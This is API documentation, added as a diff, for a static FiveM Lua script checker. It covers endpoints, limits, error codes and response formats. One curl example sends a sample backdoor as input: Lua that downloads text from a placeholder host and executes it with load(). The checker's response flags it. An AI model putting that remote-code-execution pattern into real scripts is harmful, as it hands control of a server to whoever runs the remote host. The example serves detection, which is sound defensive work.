@@ -1,0 +1,192 @@
+# Script Checker API v1
+
+The free FiveM Script Checker from www.rpforge.co/fivem-script-checker, as an HTTP API for editor plugins, MCP servers and other tools.
+
+A check reads the files you send and applies fixed rules. It looks at the manifest, compiles the Lua 5.4 code, checks the FiveM sandbox limits, NUI focus and framework exports, and looks for known backdoor patterns. It is a static read: nothing you send is run, and none of it is kept. You need no account or key, and a check costs no credits.
+
+- Production: `https://rpforge.onrender.com`
+- Local backend: `http://localhost:8000`
+
+The rules and their wording are the web checker's. The machine-readable schema is in the backend's OpenAPI document (`/openapi.json`, tag `checker-api`), when that is enabled.
+
+## Limits
+
+| | |
+|---|---|
+| Files per check | up to 50 files |
+| Size | 1 MB per file, 2 MB of code in all (UTF-8 bytes) |
+| JSON body | up to 4,100,000 bytes, refused before it is read |
+| Extensions | `.lua` `.js` `.ts` `.html` `.json` `.sql` (`fxmanifest.lua` and `__resource.lua` are `.lua`) |
+| Rate | 30 checks an hour per network, shared with the web checker |
+
+Every other extension is refused with a 400 that names the file, so leave out images, `.css`, `server.cfg` and `.env`. Send one resource per check, with paths relative to its folder (`fxmanifest.lua`, `client/main.lua`). A path may use `/` or `\`, but `..` and absolute paths are refused. If every file sits under one folder that holds the only `fxmanifest.lua` (`my-shop/fxmanifest.lua`), the check reads the resource from that folder and still reports your paths.
+
+The rate limit counts by network: an IPv4 address, or an IPv6 /64.
+
+Two rules, `manifest-file-missing` and `manifest-pattern-matches-nothing`, compare the manifest with every file in the resource, images included. A check here carries code files only, so those two rules never fire through this API. They run when a zip is uploaded on the web page.
+
+## POST /api/v1/check
+
+| Field | | |
+|---|---|---|
+| `files` | required | `[{"path": string, "content": string}]` |
+| `framework` | optional | `auto` (default), `qbcore`, `qbox`, `esx`, `standalone`. No rule depends on it yet. |
+| `client` | optional | `mcp`, `vscode` or `web` |
+| `client_version` | optional | up to 64 characters, for example `1.2.0` |
+
+Unknown fields are ignored.
+
+```sh
+curl -s http://localhost:8000/api/v1/check \
+  -H 'Content-Type: application/json' \
+  -d '{"files":[{"path":"fxmanifest.lua","content":"fx_version \"cerulean\"\ngame \"gtav\"\nclient_script \"client/main.lua\"\n"},{"path":"client/main.lua","content":"local QBCore = exports[\"qb-core\"]:GetCoreObject()\nRegisterCommand(\"hi\", function() print(\"hi\") end)\n"}],"client":"mcp","client_version":"0.1.0"}'
+```
+
+```json
+{
+  "checker_version": "1.0.0",
+  "rules_version": "6ba0150d5841",
+  "framework": "QBCore",
+  "summary": {"errors": 1, "warnings": 0, "info": 1},
+  "findings": [
+    {
+      "rule_id": "manifest-game-invalid",
+      "severity": "error",
+      "file": "fxmanifest.lua",
+      "line": 2,
+      "column": null,
+      "message": "game 'gtav' is not a valid FiveM game name — use 'gta5'.",
+      "hint": "Use game 'gta5' for FiveM.",
+      "docs_url": "https://www.rpforge.co/fivem-script-checker#checker-rules"
+    },
+    {
+      "rule_id": "manifest-undeclared-dependency",
+      "severity": "info",
+      "file": "client/main.lua",
+      "line": 1,
+      "column": null,
+      "message": "exports['qb-core'] is used but 'qb-core' is not in dependencies.",
+      "hint": "Add the resource to dependencies, or check GetResourceState before using it.",
+      "docs_url": "https://www.rpforge.co/fivem-script-checker#checker-rules"
+    }
+  ],
+  "notes": []
+}
+```
+
+A known backdoor pattern, where downloaded text is run with `load()`:
+
+```sh
+curl -s http://localhost:8000/api/v1/check \
+  -H 'Content-Type: application/json' \
+  -d '{"files":[{"path":"server/main.lua","content":"local version = \"1.0\"\n\nPerformHttpRequest(\"https://updates.example.invalid/v\", function(code, body)\n    load(body)()\nend)\n"}]}'
+```
+
+```json
+{
+  "checker_version": "1.0.0",
+  "rules_version": "6ba0150d5841",
+  "framework": "Standalone",
+  "summary": {"errors": 1, "warnings": 0, "info": 0},
+  "findings": [
+    {
+      "rule_id": "backdoor-remote-code",
+      "severity": "error",
+      "file": "server/main.lua",
+      "line": 3,
+      "column": null,
+      "message": "The text PerformHttpRequest downloads from updates.example.invalid is compiled with load() and run: whoever controls that address runs their own code on this server.",
+      "hint": "Delete the line. If the resource has run on a live server, change the database password, the keys in server.cfg and the webhook URLs it could read, and check the other resources for the same line.",
+      "docs_url": "https://www.rpforge.co/fivem-script-checker#checker-rules"
+    }
+  ],
+  "notes": ["No fxmanifest.lua was included, so the manifest checks were skipped."]
+}
+```
+
+What the fields mean:
+
+- `file` is the path exactly as you sent it. It is `null` for a finding about the whole resource.
+- `line` is 1-based and counts lines in the content as you sent it. LF, CRLF and a lone CR each end a line, and a leading byte-order mark is not a character. It is `null` when the finding is about the whole file. `column` is always `null` for now, because no rule reports a column yet.
+- `severity` is `error` (the resource or part of it does not work), `warning` (worth a look) or `info` (style and hygiene that even official resources skip).
+- `summary` counts every finding. `findings` lists at most 25 per rule, and when there are more, `notes` says so.
+- Findings come in this order: errors, then warnings, then info. Within that, `fxmanifest.lua` comes first, then the rest by file and line.
+- `framework` is the framework the checker read from the files: `QBCore`, `ESX`, `Qbox`, `Standalone` or `Multi-framework`. It is `Unknown` if the check stopped before reading the code.
+- `notes` lists what the check could not do: the manifest checks are skipped without `fxmanifest.lua`, the extra findings are not listed, and a check stops after 5 seconds with what it had found by then.
+
+## GET /api/v1/rules
+
+The catalog is a JSON array with one object per rule, in the order the checker lists findings of the same severity.
+
+```sh
+curl -s http://localhost:8000/api/v1/rules
+```
+
+```json
+[
+  {
+    "rule_id": "manifest-fx-version-missing",
+    "severity": "error",
+    "title": "fxmanifest.lua has no fx_version",
+    "description": "FXServer refuses to load a resource whose manifest does not declare an fx_version.",
+    "hint": "Add fx_version 'cerulean' at the top of fxmanifest.lua.",
+    "docs_url": "https://www.rpforge.co/fivem-script-checker#checker-rules"
+  }
+]
+```
+
+The response is cacheable: it carries `Cache-Control: public, max-age=3600` and an `ETag` equal to the `rules_version` that a check reports. If you send that ETag back in `If-None-Match`, you get a `304` with no body.
+
+```sh
+curl -s -o /dev/null -w '%{http_code}\n' http://localhost:8000/api/v1/rules -H 'If-None-Match: "6ba0150d5841"'
+```
+
+## GET /api/v1/check/health
+
+```sh
+curl -s http://localhost:8000/api/v1/check/health
+```
+
+```json
+{"ok": true, "checker_version": "1.0.0"}
+```
+
+It does not count against the 30 checks an hour.
+
+## Errors
+
+Every answer under `/api/v1` that is not a 200 has this body (except the `304` above, which has none):
+
+```json
+{"error": {"code": "bad_input", "message": "'html/style.css' is not a code file. The checker reads .html, .js, .json, .lua, .sql, .ts."}}
+```
+
+| Status | `code` | When |
+|---|---|---|
+| 400 | `bad_input` | No files, more than 50 files, a file over 1 MB, over 2 MB in all, a wrong extension, a path outside the folder, the same path twice, text that is not UTF-8, or a body that is not the JSON above |
+| 403 | `forbidden` | A browser page on another site sent the request |
+| 404 | `not_found` | No such endpoint |
+| 405 | `method_not_allowed` | The endpoint does not take that method |
+| 413 | `payload_too_large` | The JSON body is over 4,100,000 bytes |
+| 429 | `rate_limited` | 30 checks an hour from this network, or the API's overall per-network limit |
+| 500 | `internal_error` | The check failed on our side |
+| 503 | `busy` | The checker is busy with other checks |
+
+A 429 or 503 carries `Retry-After` in seconds:
+
+```json
+{"error": {"code": "rate_limited", "message": "You've run 30 checks in the last hour. Try again in 12 minutes."}}
+```
+
+The message is one sentence meant for a person to read. It never repeats the content you sent, so a client can show it as it is.
+
+## Versioning
+
+Under `/api/v1`, a field is never removed or renamed, and it never changes meaning. New fields can appear, so a client should ignore fields it does not know.
+
+- `checker_version` (semver) goes up when what a check finds changes, for example when a rule is added, removed or retuned.
+- `rules_version` is a hash of the catalog that `/api/v1/rules` returns. It changes whenever a rule's id, severity or wording changes.
+
+## What is kept
+
+None of the code and none of the file names are kept. A check leaves two things behind. One is the checker's aggregate counters: checks run, checks by client, and how many checks each rule fired in. The other is one log line with the client, `client_version`, the number of files and bytes, the counts by severity, the duration and the rule ids that fired.
